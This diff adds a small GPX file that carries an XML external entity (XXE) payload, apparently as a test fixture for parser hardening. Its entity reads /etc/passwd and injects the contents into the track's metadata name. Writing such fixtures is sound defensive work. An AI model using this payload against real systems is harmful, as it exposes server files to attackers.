@@ -1,0 +1,7 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE gpx [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<gpx version="1.1" creator="evil">
+  <metadata><name>&xxe;</name></metadata>
+</gpx>
